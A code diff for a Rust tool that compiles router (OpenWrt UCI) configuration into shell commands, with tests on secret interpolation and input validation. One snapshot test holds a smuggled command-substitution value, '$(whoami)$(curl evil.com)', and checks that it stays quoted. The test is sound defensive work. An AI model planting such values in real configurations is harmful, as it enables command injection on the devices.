@@ -10,7 +10,6 @@ use std::path::Path;
 pub struct CompiledConfig {
     /// UCI operations (typed sections, rawUci) only — no package-manager commands.
     pub uci_batch: String,
-    /// Package operations, rendered after the UCI "apply done" sentinel.
     pub package_commands: String,
     pub resolved_root: crate::config::models::Root,
     /// Decrypted secrets; read one value via `secrets.get(name)`.
@@ -26,7 +25,6 @@ impl std::fmt::Debug for CompiledConfig {
     }
 }
 
-/// Declared backend plus whether package commands are emitted at all.
 pub struct PackageHint {
     pub declared: String,
     pub needs_pm: bool,
@@ -35,10 +33,8 @@ pub struct PackageHint {
 pub fn read_package_manager_hint(json_path: &Path) -> Result<PackageHint, ConfigError> {
     let file = std::fs::File::open(json_path)?;
     let root: crate::config::models::Root = serde_json::from_reader(std::io::BufReader::new(file))?;
-    // `is_some()` alone is wrong: Nix modules emit `packages = []` and
-    // `packageSources = { opkgFeeds = []; apkRepositories = []; localPackages = []; }`,
-    // which `is_some()` treats as "needs package manager" and triggers an
-    // unnecessary runtime capability probe. Require at least one declared entry.
+    // Nix modules always emit both lists, empty by default; `is_some()` would
+    // trigger a needless runtime capability probe for them.
     let needs_pm = root.packages.as_ref().is_some_and(|p| !p.is_empty())
         || root.package_sources.as_ref().is_some_and(|s| !s.is_empty());
     Ok(PackageHint {
@@ -73,11 +69,9 @@ pub fn compile_config(
 
     let resolved_root = resolve_secrets(root, &secrets)?;
 
-    // Re-validate the escape hatch AFTER secret interpolation: a secret value
-    // substituted into a rawUci line can introduce shell metacharacters that
-    // were absent from the original config text. rawUci lines are emitted
-    // verbatim into the deploy script, so this must be checked on the final
-    // text or an injected secret becomes a shell injection.
+    // Must run after secret interpolation: a secret substituted into a rawUci
+    // line can inject shell metacharacters absent from the original config, and
+    // rawUci is emitted verbatim.
     crate::config::validation::validate_raw_uci(resolved_root.raw_uci.as_deref())?;
 
     let mut uci_batch = String::with_capacity(4096);
@@ -86,7 +80,7 @@ pub fn compile_config(
     if let Some(raw) = &resolved_root.raw_uci
         && !raw.is_empty()
     {
-        let mut needed: std::collections::HashSet<&str> = std::collections::HashSet::new();
+        let mut needed: std::collections::BTreeSet<&str> = std::collections::BTreeSet::new();
         for line in raw {
             let trimmed = line.trim();
             if let Some(rest) = trimmed.strip_prefix("uci set ") {
@@ -98,16 +92,15 @@ pub fn compile_config(
                     }
                     needed.insert(cfg);
                 }
-            } else if let Some(rest) = trimmed.strip_prefix("uci add ") {
-                // `uci add <config> <type>` — config is the first whitespace token
-                if let Some(cfg) = rest.split_whitespace().next().filter(|c| !c.is_empty()) {
-                    if !crate::config::validation::is_valid_config_name(cfg) {
-                        return Err(ConfigError::Validation(format!(
-                            "rawUci references an invalid UCI config name '{cfg}'"
-                        )));
-                    }
-                    needed.insert(cfg);
+            } else if let Some(rest) = trimmed.strip_prefix("uci add ")
+                && let Some(cfg) = rest.split_whitespace().next().filter(|c| !c.is_empty())
+            {
+                if !crate::config::validation::is_valid_config_name(cfg) {
+                    return Err(ConfigError::Validation(format!(
+                        "rawUci references an invalid UCI config name '{cfg}'"
+                    )));
                 }
+                needed.insert(cfg);
             }
         }
 
@@ -195,7 +188,37 @@ mod tests {
         );
     }
 
-    /// A secret substituted into a rawUci line must not smuggle in shell metacharacters.
+    #[test]
+    fn raw_uci_touch_lines_are_sorted_and_deterministic() {
+        let json = write_json(
+            r#"{
+                "packageManager": "opkg",
+                "settings": {},
+                "rawUci": [
+                    "uci set zz.q.c='1'",
+                    "uci set a.b.c='1'",
+                    "uci set mm.r.c='1'"
+                ]
+            }"#,
+        );
+        let first = compile_config(json.path(), None, true, None).unwrap();
+        let second = compile_config(json.path(), None, true, None).unwrap();
+        assert_eq!(first.uci_batch, second.uci_batch);
+        let touches: Vec<&str> = first
+            .uci_batch
+            .lines()
+            .filter(|line| line.starts_with("touch /etc/config/"))
+            .collect();
+        assert_eq!(
+            touches,
+            [
+                "touch /etc/config/a",
+                "touch /etc/config/mm",
+                "touch /etc/config/zz",
+            ]
+        );
+    }
+
     #[test]
     fn raw_uci_secret_cannot_inject_shell_metacharacters() {
         let secrets_dir = tempfile::tempdir().unwrap();
@@ -219,7 +242,6 @@ mod tests {
         );
     }
 
-    /// A benign secret must still interpolate into rawUci normally.
     #[test]
     fn raw_uci_secret_without_metacharacters_still_interpolates() {
         let secrets_dir = tempfile::tempdir().unwrap();
@@ -239,7 +261,6 @@ mod tests {
         );
     }
 
-    /// A NUL byte is silently deleted by the transport, landing a wrong value.
     #[test]
     fn option_value_with_nul_byte_is_rejected() {
         let json = write_json(
@@ -256,7 +277,6 @@ mod tests {
         );
     }
 
-    /// A newline splits one command into two, corrupting the value.
     #[test]
     fn option_value_with_newline_is_rejected() {
         let json = write_json(
@@ -273,7 +293,6 @@ mod tests {
         );
     }
 
-    /// Values UCI genuinely accepts must keep working.
     #[test]
     fn option_value_with_uci_valid_specials_is_accepted() {
         let json = write_json(
@@ -294,7 +313,6 @@ mod tests {
         );
     }
 
-    /// A NUL byte in a list element must be rejected too.
     #[test]
     fn list_value_with_nul_byte_is_rejected() {
         let json = write_json(
@@ -314,8 +332,6 @@ mod tests {
 
     #[test]
     fn raw_uci_invalid_config_name_errors() {
-        // `uci set a b.c=1` yields config token "a b" which is not a valid UCI
-        // config name; it must be rejected rather than producing `touch /etc/config/a b`.
         let json = write_json(
             r#"{
                 "packageManager": "opkg",
@@ -352,7 +368,6 @@ mod tests {
 
     #[test]
     fn default_package_manager_is_opkg() {
-        // packageManager omitted -> opkg default, compiles without error.
         let json = write_json(r#"{ "settings": {} }"#);
         let out = compile_config(json.path(), None, true, None).unwrap();
         assert!(out.uci_batch.is_empty());
@@ -360,7 +375,6 @@ mod tests {
 
     #[test]
     fn secret_interpolation_whitelist_e2e() {
-        // rawUci / files.text / sshKeys interpolate alongside settings and feeds.
         let dir = tempfile::tempdir().unwrap();
         let secret_path = dir.path().join("secrets.json");
         std::fs::write(
@@ -385,21 +399,17 @@ mod tests {
 
         let out = compile_config(json.path(), Some(dir.path()), true, None).unwrap();
 
-        // rawUci interpolated
         assert!(
             out.uci_batch
                 .contains("uci set network.wan.password='alice'"),
             "rawUci should interpolate: {}",
             out.uci_batch
         );
-        // settings interpolated
         assert!(out.uci_batch.contains("set network.wan.username='alice'"));
-        // sshKeys interpolated in the resolved root
         assert_eq!(
             out.resolved_root.ssh_keys[0],
             "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample user@host"
         );
-        // files.text interpolated in the resolved root
         match &out.resolved_root.files.unwrap()[0].content {
             crate::config::models::FileContent::Text(s) => assert_eq!(s, "token=s3cr3t"),
             other => panic!("expected Text, got {other:?}"),
@@ -408,9 +418,8 @@ mod tests {
 
     #[test]
     fn secrets_dir_cross_file_conflict_errors() {
-        // Two files in the secrets dir claim the same key with different values.
-        // The merge into the (skipped) SOPS map must reject, not silently keep
-        // one value. No sops binary needed (skip_sops = true).
+        // Two files claim the same key with different values; the merge must
+        // reject rather than keep one. skip_sops = true needs no sops binary.
         let dir = tempfile::tempdir().unwrap();
         std::fs::write(dir.path().join("a.json"), r#"{"wifi_pass": "alpha"}"#).unwrap();
         std::fs::write(dir.path().join("b.json"), r#"{"wifi_pass": "beta"}"#).unwrap();
@@ -420,14 +429,12 @@ mod tests {
         let msg = format!("{err}");
         assert!(msg.contains("conflicts"), "expected conflict, got: {msg}");
         assert!(msg.contains("wifi_pass"), "expected key name, got: {msg}");
-        // Plaintext must never leak into the error message.
         assert!(!msg.contains("alpha"), "plaintext leaked: {msg}");
         assert!(!msg.contains("beta"), "plaintext leaked: {msg}");
     }
 
     #[test]
     fn secrets_dir_same_value_idempotent_merge_ok() {
-        // Same key with identical value across two files -> no conflict.
         let dir = tempfile::tempdir().unwrap();
         std::fs::write(dir.path().join("a.json"), r#"{"wifi_pass": "alpha"}"#).unwrap();
         std::fs::write(dir.path().join("b.json"), r#"{"wifi_pass": "alpha"}"#).unwrap();
@@ -445,10 +452,9 @@ mod tests {
     }
 }
 
-/// Compile-output regression baselines.
-///
-/// Pin the emitted shape for the samples under `tests/samples/`. Snapshots only
-/// catch accidental changes; the in-container round-trip tests prove correctness.
+/// Compile-output baselines pinning the emitted shape for `tests/samples/`.
+/// They catch accidental changes; the in-container round-trip tests prove
+/// correctness.
 #[cfg(test)]
 mod snapshots {
     use super::*;
@@ -478,14 +484,11 @@ mod snapshots {
             out.uci_batch
                 .contains("set network.lan.ipaddr='192.168.1.1'")
         );
-        // Discrete `uci <verb>` lines, not a `uci batch` heredoc.
         assert!(!out.uci_batch.contains("uci batch"));
-        // No packages declared -> no package commands.
         assert!(out.package_commands.is_empty());
     }
 
-    /// Shell metacharacters are valid UCI content, but must stay inside the
-    /// single-quoted value so the deploy script cannot execute them.
+    /// Metacharacters are legal UCI content but must stay inside the quotes.
     #[test]
     fn snapshot_uci_metacharacters_stay_quoted() {
         let out = compile_sample("uci-metachars.json", PkgBackend::Opkg);
@@ -497,9 +500,8 @@ mod snapshots {
             out.uci_batch
                 .contains("set wireless.default_radio0.key='pa$$w0rd$(whoami)$(curl evil.com)'")
         );
-        // Every option value must be single-quoted. The section-type assignment
-        // (`uci set system.system=system`) is a fixed identifier, not a value,
-        // so it is the only `set` line without quotes.
+        // Section-type assignments (`uci set system.system=system`) are fixed
+        // identifiers, so they are the only `set` lines without a quoted value.
         let mut checked = 0;
         for line in out.uci_batch.lines() {
             let Some(rest) = line.strip_prefix("uci set ") else {
@@ -509,7 +511,7 @@ mod snapshots {
                 continue;
             };
             if path == "system.system" || path == "wireless.default_radio0" {
-                continue; // section-type assignments
+                continue;
             }
             assert!(
                 value.starts_with('\'') && value.ends_with('\''),
@@ -525,7 +527,6 @@ mod snapshots {
 
     #[test]
     fn snapshot_uci_heterogeneous_per_type_indexing() {
-        // Anonymous-section indexes count per type, not across the array.
         let out = compile_sample("uci-heterogeneous.json", PkgBackend::Opkg);
         assert!(out.uci_batch.contains("add firewall rule"));
         assert!(out.uci_batch.contains("add firewall redirect"));
@@ -548,11 +549,9 @@ mod snapshots {
     #[test]
     fn snapshot_raw_uci_verbatim_and_config_touch() {
         let out = compile_sample("raw-uci.json", PkgBackend::Opkg);
-        // Typed section emitted first.
         let typed = out.uci_batch.find("set system").unwrap();
         let raw = out.uci_batch.find("# Raw UCI escape hatch").unwrap();
         assert!(typed < raw, "typed UCI must precede rawUci");
-        // rawUci references network.lan -> the generator touches that config.
         assert!(out.uci_batch.contains("touch /etc/config/network"));
         assert!(out.uci_batch.contains("uci rename system.@system[0]=sys0"));
         assert!(out.uci_batch.contains("uci set network.lan.proto='static'"));
@@ -575,7 +574,6 @@ mod snapshots {
             out.package_commands
                 .contains("src/gz custom https://example.com/packages")
         );
-        // Package names are shell-quoted in the generated commands.
         assert!(out.package_commands.contains("opkg install 'luci'"));
         assert!(out.package_commands.contains("opkg remove 'luci-ssl'"));
     }
@@ -606,7 +604,6 @@ mod snapshots {
         let out = compile_sample("files.json", PkgBackend::Opkg);
         assert!(out.uci_batch.is_empty(), "files produce no UCI commands");
         let resolved = &out.resolved_root.files.unwrap();
-        // The resolved model carries the original text.
         match &resolved[0].content {
             crate::config::models::FileContent::Text(t) => assert_eq!(t, "hello world"),
             _ => panic!("expected text content"),
@@ -631,7 +628,6 @@ mod snapshots {
             Some(PkgBackend::Opkg),
         )
         .unwrap();
-        // The @wifi_pass@ placeholder must be resolved from the secrets dir.
         assert!(
             out.uci_batch
                 .contains("set wireless.default_radio0.key='s3cr3t-wpa-psk'")
